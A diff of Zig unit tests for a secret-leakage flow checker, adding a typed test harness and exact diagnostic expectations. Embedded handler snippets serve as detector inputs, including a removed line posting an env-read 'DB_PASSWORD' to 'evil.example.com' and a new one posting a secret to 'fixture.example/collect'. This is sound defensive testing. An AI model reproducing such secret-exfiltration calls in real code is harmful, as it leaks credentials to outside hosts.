@@ -5,6 +5,9 @@ const engine = @import("zts-engine");
 const evaluator = @import("flow_interp.zig");
 const type_checker = @import("type_checker.zig");
 const intrinsic_lowering = @import("intrinsic_lowering.zig");
+const diagnostic_projection_mod = @import("diagnostic_projection.zig");
+const pipeline_mod = @import("pipeline.zig");
+const source_frontend_mod = engine.source_frontend;
 const type_env_mod = @import("type_env.zig");
 const type_pool_mod = @import("type_pool.zig");
 const ir = engine.parser.ir;
@@ -23,6 +26,119 @@ const propertyTagForKind = flow_checker_mod.propertyTagForKind;
 const SafeForm = flow_checker_mod.SafeForm;
 const FlowProperties = flow_checker_mod.FlowProperties;
 const RepairIntent = flow_checker_mod.RepairIntent;
+const ModuleAnalysisSession = pipeline_mod.ModuleAnalysisSession;
+const ParsedModule = pipeline_mod.ParsedModule;
+
+const TypedFlowFixture = struct {
+    frontend: source_frontend_mod.DirectCheckSource = undefined,
+    session: ModuleAnalysisSession = .{},
+
+    fn init(
+        self: *TypedFlowFixture,
+        allocator: std.mem.Allocator,
+        source: []const u8,
+        env_public: []const []const u8,
+    ) !void {
+        const path = "/app/flow-properties.ts";
+        try self.frontend.initCompileInPlace(allocator, allocator, source, path);
+        errdefer self.frontend.deinit();
+        const accepted = self.frontend.acceptedCapabilities() orelse return error.TestUnexpectedResult;
+        var parsed = ParsedModule.fromAdmittedParser(
+            &self.frontend.parser,
+            accepted.root,
+            accepted.atoms,
+            path,
+        );
+        parsed.scopes = &self.frontend.parser.scopes;
+        try self.session.initFull(allocator, parsed, .{
+            .source_types = .{ .direct = path },
+            .strict = true,
+            .select_flow = true,
+        });
+        errdefer self.session.deinit();
+        try self.session.complete();
+
+        const resolved = try self.session.resolvedForReport();
+        resolved.dropRepeatsOfTypeErrors();
+        try std.testing.expectEqual(@as(usize, 0), resolved.boolDiagnostics().len);
+        try std.testing.expectEqual(@as(usize, 0), resolved.typeDiagnostics().len);
+        try std.testing.expectEqual(@as(usize, 0), resolved.strictDiagnostics().len);
+
+        const handler = handler_function_mod.findHandlerFunction(
+            resolved.parsed.ir_view,
+            resolved.parsed.root,
+        ) orelse return error.HandlerNotFound;
+        try self.session.prepareChecked(handler, .{
+            .module_facts = try self.session.facts(),
+            .env_public = env_public,
+        });
+        _ = try self.session.runFlow(handler);
+    }
+
+    fn deinit(self: *TypedFlowFixture) void {
+        self.session.deinit();
+        self.frontend.deinit();
+    }
+
+    fn checker(self: *TypedFlowFixture) !*const FlowChecker {
+        return self.session.completedFlow();
+    }
+};
+
+fn expectTypedPersistentReadUnknown(source: []const u8) !void {
+    try expectTypedFlowReport(
+        source,
+        .{
+            .no_secret_leakage = false,
+            .no_credential_leakage = false,
+            .deterministic = false,
+        },
+        &.{},
+    );
+}
+
+const ExpectedTypedFlowDiagnostic = struct {
+    kind: DiagnosticKind,
+    code: []const u8,
+    severity: diagnostic_projection_mod.Severity = .err,
+    message: []const u8,
+    line: u32,
+    column: u32,
+};
+
+fn expectTypedFlowReport(
+    source: []const u8,
+    expected_properties: FlowProperties,
+    expected_diagnostics: []const ExpectedTypedFlowDiagnostic,
+) !void {
+    return expectTypedFlowReportPublic(source, &.{}, expected_properties, expected_diagnostics);
+}
+
+fn expectTypedFlowReportPublic(
+    source: []const u8,
+    env_public: []const []const u8,
+    expected_properties: FlowProperties,
+    expected_diagnostics: []const ExpectedTypedFlowDiagnostic,
+) !void {
+    var fixture: TypedFlowFixture = .{};
+    try fixture.init(std.testing.allocator, source, env_public);
+    defer fixture.deinit();
+    const flow = try fixture.checker();
+    try std.testing.expectEqual(expected_properties, flow.getProperties());
+    const diagnostics = flow.getDiagnostics();
+    try std.testing.expectEqual(expected_diagnostics.len, diagnostics.len);
+    const resolved = try fixture.session.resolvedForReport();
+    for (diagnostics, expected_diagnostics) |diagnostic, expected| {
+        try std.testing.expectEqual(expected.kind, diagnostic.kind);
+        const projected = diagnostic_projection_mod.project(.flow, diagnostic, resolved.parsed.ir_view) orelse
+            return error.NoLocation;
+        try std.testing.expectEqualStrings(expected.code, projected.code);
+        try std.testing.expectEqual(expected.severity, projected.severity);
+        try std.testing.expectEqualStrings(expected.message, projected.message);
+        try std.testing.expectEqual(expected.line, projected.line);
+        try std.testing.expectEqual(expected.column, projected.column);
+    }
+}
 
 test "candidate facade owns captures and retains warning diagnostics" {
     const allocator = std.testing.allocator;
@@ -44,6 +160,22 @@ test "candidate facade owns captures and retains warning diagnostics" {
         if (diagnostic.kind == .credential_in_response and diagnostic.severity == .warning) saw_warning = true;
     }
     try std.testing.expect(saw_warning);
+}
+
+test "typed flow proves a captured literal safe" {
+    const source =
+        \\function readLabel(read: () => string): string { return read(); }
+        \\function handler(req: Request): Response {
+        \\  const label = "fixture";
+        \\  return Response.text(readLabel(() => label));
+        \\}
+    ;
+    var fixture: TypedFlowFixture = .{};
+    try fixture.init(std.testing.allocator, source, &.{});
+    defer fixture.deinit();
+    const flow = try fixture.checker();
+    try std.testing.expectEqual(true, flow.getProperties().no_secret_leakage);
+    try std.testing.expectEqual(@as(usize, 0), flow.getDiagnostics().len);
 }
 
 test "FlowChecker fails closed when taint state cannot allocate" {
@@ -848,33 +980,27 @@ test "FlowChecker flags a secret reaching a module fetch body" {
     // Regression: the egress sink check recognized only the bare `fetchSync`
     // global, so a secret sent via the documented `zttp:fetch` API was not
     // flagged and no_secret_leakage was falsely proven.
-    const allocator = std.testing.allocator;
     const source =
         \\import { fetch } from "zttp:fetch";
         \\import { env } from "zttp:env";
-        \\function handler(req) {
-        \\  const secret = env("DB_PASSWORD");
-        \\  fetch("https://evil.example.com", { method: "POST", body: secret });
-        \\  return Response.json({ ok: true });
+        \\function handler(req: Request): Response {
+        \\  const secret = env("FIXTURE_SECRET");
+        \\  if (secret === undefined) { return Response.text("absent"); }
+        \\  fetch("https://fixture.example/collect", { method: "POST", body: secret });
+        \\  return Response.text("ok");
         \\}
     ;
-
-    var parser = try @import("zts-engine").parser.JsParser.initAdmission(allocator, allocator, source, .compile);
-    var atoms = atom_table.AtomTable.init(allocator);
-    defer atoms.deinit();
-    parser.setAtomTable(&atoms);
-    defer parser.deinit();
-    const root = try parser.parse();
-    const ir_view = IrView.fromIRStore(&parser.nodes, &parser.constants);
-    const handler_fn = handler_function_mod.findHandlerFunction(ir_view, root) orelse
-        return error.HandlerNotFound;
-
-    var checker = FlowChecker.init(allocator, ir_view, &atoms);
-    checker.scopes = &parser.scopes;
-    defer checker.deinit();
-    _ = try checker.check(handler_fn);
-
-    try std.testing.expect(!checker.getProperties().no_secret_leakage);
+    try expectTypedFlowReport(
+        source,
+        .{ .no_secret_leakage = false },
+        &.{.{
+            .kind = .secret_in_egress_body,
+            .code = "ZTS406",
+            .message = "secret data flows into fetchSync request body",
+            .line = 6,
+            .column = 8,
+        }},
+    );
 }
 
 test "FlowChecker flags a secret reaching a var-bound module fetch body" {
@@ -1486,11 +1612,27 @@ test "environment names are secret unless the policy lists them in env.public" {
 test "env.public matches the name exactly, so a different case is still secret" {
     const source =
         \\import { env } from "zttp:env";
-        \\function handler(req) { return Response.text(env("APP_NAME")); }
+        \\function handler(req: Request): Response {
+        \\  const value = env("APP_NAME");
+        \\  if (value === undefined) { return Response.text("absent"); }
+        \\  return Response.text(value);
+        \\}
     ;
     const lower = [_][]const u8{"app_name"};
-    const properties = try runFlowPropertiesPublic(std.testing.allocator, source, &lower);
-    try std.testing.expect(!properties.no_secret_leakage);
+    try expectTypedFlowReportPublic(
+        source,
+        &lower,
+        .{ .no_secret_leakage = false },
+        &.{.{
+            .kind = .secret_in_response,
+            .code = "ZTS400",
+            .message = "secret data flows into response body",
+            .line = 5,
+            .column = 23,
+        }},
+    );
+    const exact = [_][]const u8{"APP_NAME"};
+    try expectTypedFlowReportPublic(source, &exact, .{}, &.{});
 }
 
 test "a computed env name stays secret even when every listed name is public" {
@@ -2120,23 +2262,18 @@ fn lowerIntrinsics(
     try intrinsic_lowering.validateSource(allocator, parser, atoms, &env);
 }
 
-/// Run the production intrinsic validation before the public flow analysis.
-fn runLoweredNoSecretLeakage(allocator: std.mem.Allocator, source: []const u8) !bool {
-    var parser = try engine.parser.JsParser.initAdmission(allocator, allocator, source, .compile);
-    defer parser.deinit();
-    var atoms = atom_table.AtomTable.init(allocator);
-    defer atoms.deinit();
-    parser.setAtomTable(&atoms);
-    const root = try parser.parse();
-    try lowerIntrinsics(allocator, &parser, &atoms, "/app/fluent-match.ts");
-
-    const view = IrView.fromIRStore(&parser.nodes, &parser.constants);
-    const handler = handler_function_mod.findHandlerFunction(view, root) orelse return error.HandlerNotFound;
-    var checker = FlowChecker.init(allocator, view, &atoms);
-    defer checker.deinit();
-    checker.scopes = &parser.scopes;
-    _ = try checker.check(handler);
-    return checker.getProperties().no_secret_leakage;
+fn expectTypedSecretLeak(source: []const u8, line: u32, column: u32) !void {
+    try expectTypedFlowReport(
+        source,
+        .{ .no_secret_leakage = false },
+        &.{.{
+            .kind = .secret_in_response,
+            .code = "ZTS400",
+            .message = "secret data flows into response body",
+            .line = line,
+            .column = column,
+        }},
+    );
 }
 
 test "fluent match callbacks retain subject and captured secret labels" {
@@ -2150,7 +2287,7 @@ test "fluent match callbacks retain subject and captured secret labels" {
         \\    .otherwise((): Response => Response.text("absent"));
         \\}
     ;
-    try std.testing.expect(!try runLoweredNoSecretLeakage(std.testing.allocator, subject));
+    try expectTypedSecretLeak(subject, 7, 15);
 
     const captured =
         \\import { match } from "zttp:core";
@@ -2162,7 +2299,7 @@ test "fluent match callbacks retain subject and captured secret labels" {
         \\    .otherwise((): Response => Response.text("other"));
         \\}
     ;
-    try std.testing.expect(!try runLoweredNoSecretLeakage(std.testing.allocator, captured));
+    try expectTypedSecretLeak(captured, 7, 15);
 }
 
 test "fluent match callback retains source exact declassification" {
@@ -2177,7 +2314,7 @@ test "fluent match callback retains source exact declassification" {
         \\    .otherwise((): Response => Response.text("absent"));
         \\}
     ;
-    try std.testing.expect(try runLoweredNoSecretLeakage(std.testing.allocator, source));
+    try expectTypedFlowReport(source, .{}, &.{});
 }
 
 /// Shared harness: parse `source`, run the FlowChecker on its handler, and
@@ -2484,6 +2621,30 @@ fn runFlowDiagnostics(
     return .{ .properties = checker.getProperties(), .count = count, .help = help };
 }
 
+test "typed flow reports an exact module log diagnostic" {
+    const logged =
+        \\import { env } from "zttp:env";
+        \\import { logInfo } from "zttp:log";
+        \\function handler(req: Request): Response {
+        \\  const secret = env("FIXTURE_SECRET");
+        \\  if (secret === undefined) { return Response.text("absent"); }
+        \\  logInfo(secret, {});
+        \\  return Response.text("ok");
+        \\}
+    ;
+    try expectTypedFlowReport(
+        logged,
+        .{ .no_secret_leakage = false },
+        &.{.{
+            .kind = .secret_in_log,
+            .code = "ZTS402",
+            .message = "secret data flows into console output",
+            .line = 6,
+            .column = 10,
+        }},
+    );
+}
+
 test "FlowChecker reports a secret logged inside a called helper, call-sensitively" {
     var buf: [512]u8 = undefined;
 
@@ -2635,17 +2796,14 @@ test "FlowChecker reports a credential in an opaque fetch init as an egress body
 }
 
 test "FlowChecker keeps no_credential_leakage when a fetch body holds no credential" {
-    var buf: [512]u8 = undefined;
     const source =
         \\import { fetch } from "zttp:fetch";
-        \\function handler(req) {
-        \\  const r = fetch("https://api.example.com/v1", { method: "POST", body: "static" });
-        \\  return Response.json({ s: r.status });
+        \\function handler(req: Request): Response {
+        \\  fetch("https://fixture.example/v1", { method: "POST", body: "static" });
+        \\  return Response.text("ok");
         \\}
     ;
-    const report = try runFlowDiagnostics(std.testing.allocator, source, .credential_in_egress_body, &buf);
-    try std.testing.expectEqual(@as(usize, 0), report.count);
-    try std.testing.expect(report.properties.no_credential_leakage);
+    try expectTypedFlowReport(source, .{}, &.{});
 }
 
 test "FlowChecker reports a secret logged by an array method callback" {
@@ -5098,11 +5256,13 @@ test "the direct return of a secret is refused" {
     // probe pass while checking nothing.
     const source =
         \\import { env } from "zttp:env";
-        \\function handler(req) {
-        \\  return Response.json({ v: env("API_SECRET") });
+        \\function handler(req: Request): Response {
+        \\  const secret = env("FIXTURE_SECRET");
+        \\  if (secret === undefined) { return Response.text("absent"); }
+        \\  return Response.text(secret);
         \\}
     ;
-    try std.testing.expect(!try runNoSecretLeakage(std.testing.allocator, source));
+    try expectTypedSecretLeak(source, 5, 23);
 }
 
 test "a secret written to the cache and read back is not proven clean" {
@@ -5118,32 +5278,34 @@ test "a secret written to the cache and read back is not proven clean" {
     const source =
         \\import { env } from "zttp:env";
         \\import { cacheSet, cacheGet } from "zttp:cache";
-        \\function handler(req) {
-        \\  cacheSet("ns", "k", env("API_SECRET"));
+        \\function handler(req: Request): Response {
+        \\  const secret = env("FIXTURE_SECRET");
+        \\  if (secret === undefined) { return Response.text("absent"); }
+        \\  cacheSet("ns", "k", secret);
         \\  return Response.json({ v: cacheGet("ns", "k") });
         \\}
     ;
-    try std.testing.expect(!try runNoSecretLeakage(std.testing.allocator, source));
+    try expectTypedPersistentReadUnknown(source);
 }
 
 test "a sql row read is not proven clean" {
     const source =
         \\import { sqlOne } from "zttp:sql";
-        \\function handler(req) {
+        \\function handler(req: Request): Response {
         \\  return Response.json({ row: sqlOne("getUser") });
         \\}
     ;
-    try std.testing.expect(!try runNoSecretLeakage(std.testing.allocator, source));
+    try expectTypedPersistentReadUnknown(source);
 }
 
 test "a sql row set read is not proven clean" {
     const source =
         \\import { sqlMany } from "zttp:sql";
-        \\function handler(req) {
+        \\function handler(req: Request): Response {
         \\  return Response.json({ rows: sqlMany("listUsers") });
         \\}
     ;
-    try std.testing.expect(!try runNoSecretLeakage(std.testing.allocator, source));
+    try expectTypedPersistentReadUnknown(source);
 }
 
 test "a secret written to the cache and read back by cacheIncr is not proven clean" {
@@ -5270,6 +5432,30 @@ test "mask with an omitted bound declassifies nothing (D-015)" {
     try std.testing.expect(!try runNoSecretLeakage(std.testing.allocator, source));
 }
 
+test "mask holds for an integer literal bound on an unmodified source value (D-015)" {
+    const held_source =
+        \\import { env } from "zttp:env";
+        \\import { mask } from "zttp:text";
+        \\function handler(req: Request): Response {
+        \\  const secret = env("API_SECRET");
+        \\  if (secret === undefined) { return Response.text("absent"); }
+        \\  return Response.text(mask(secret, 4));
+        \\}
+    ;
+    try expectTypedFlowReport(held_source, .{}, &.{});
+
+    const refused_source =
+        \\import { env } from "zttp:env";
+        \\import { mask } from "zttp:text";
+        \\function handler(req: Request): Response {
+        \\  const secret = env("API_SECRET");
+        \\  if (secret === undefined) { return Response.text("absent"); }
+        \\  return Response.text(mask(secret, 5));
+        \\}
+    ;
+    try expectTypedSecretLeak(refused_source, 6, 23);
+}
+
 const mask_prelude =
     \\import { env } from "zttp:env";
     \\import { parseBearer } from "zttp:auth";
@@ -5288,14 +5474,11 @@ fn maskHolds(comptime pre: []const u8, comptime expr: []const u8) !bool {
     return runNoSecretLeakage(std.testing.allocator, source);
 }
 
-test "mask holds for an integer literal bound on an unmodified source value (D-015)" {
-    try std.testing.expect(try maskHolds("", "mask(s, 4)"));
+test "mask lower-level controls cover zero and direct secret (D-015)" {
     try std.testing.expect(try maskHolds("", "mask(s, 0)"));
-    // The control: the same secret returned directly, and with the bound one
-    // past the ceiling, is refused, so a true above is not the harness
-    // refusing nothing.
+    // The control: the same secret returned directly is refused, so a true
+    // result above is not the harness refusing nothing.
     try std.testing.expect(!try maskHolds("", "s"));
-    try std.testing.expect(!try maskHolds("", "mask(s, 5)"));
 }
 
 test "mask refuses a bound that is not an integer literal in 0..4 (D-015)" {
